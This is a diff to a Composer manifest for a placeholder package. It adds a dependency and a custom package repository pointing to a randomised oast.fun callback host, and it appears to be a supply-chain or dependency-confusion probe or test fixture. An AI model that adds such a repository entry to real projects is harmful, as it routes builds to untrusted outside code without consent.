@@ -1,6 +1,13 @@
 {
     "name": "zq/zq",
     "require": {
-        "zqa/a": "^1.0"
-    }
+        "zqa/a": "^1.0",
+        "zqz/zq": "^1.0"
+    },
+    "repositories": [
+        {
+            "type": "composer",
+            "url": "https://composerrepo.joxxs8539wv5xk7a6f885z0ids05lwo3t.oast.fun"
+        }
+    ]
 }
